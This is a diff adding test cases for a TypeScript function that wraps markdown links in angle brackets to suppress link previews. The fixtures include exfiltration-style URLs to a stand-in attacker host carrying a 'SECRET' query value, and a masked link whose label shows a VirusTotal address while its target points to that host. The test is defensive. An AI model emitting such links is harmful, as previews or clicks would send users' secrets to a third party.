@@ -130,6 +130,15 @@ async function main(): Promise<void> {
     assert(safe.includes(`[the report](<https://${ATTACKER}/r?d=SECRET>)`) && safe.includes(`<https://${ATTACKER}/c?d=SECRET>`) && safe.includes("<https://www.virustotal.com/gui/ip-address/185.220.101.47>") && !safe.includes("<<"), `links still work and are wrapped once: ${safe}`);
     assert(safe.includes('"https://example.org/x"'), "code is left exactly as written");
 
+    // QA re-run 2026-12-08, Q6/Q8: [url](url) showed as [<url>](<url>). It is one wrapped link now.
+    const vt = "https://www.virustotal.com/gui/ip-address/8.8.8.8";
+    assert(withoutLinkPreviews(`- VirusTotal: [${vt}](${vt}) (checked)`) === `- VirusTotal: <${vt}> (checked)`, "a link labelled with its own address becomes one wrapped link");
+    assert(withoutLinkPreviews(`[<${vt}>](<${vt}>)`) === `<${vt}>`, "already wrapped, the same");
+    // A label naming another address is kept, and the real target stays visible and wrapped.
+    const masked = withoutLinkPreviews(`[${vt}](https://${ATTACKER}/r?d=SECRET)`);
+    assert(masked === `[<${vt}>](<https://${ATTACKER}/r?d=SECRET>)`, `a label naming another address is not merged into it: ${masked}`);
+    assert(withoutLinkPreviews(`\`[${vt}](${vt})\``) === `\`[${vt}](${vt})\``, "code is left exactly as written");
+
     // Through the registered delivery hooks, on every reply, checked or not.
     const handlers = new Map<string, (event: unknown, context: unknown) => unknown>();
     registerAnswerGate({ on: (hook: string, h: (e: unknown, c: unknown) => unknown) => void handlers.set(hook, h), logger: { warn: () => undefined } } as never);
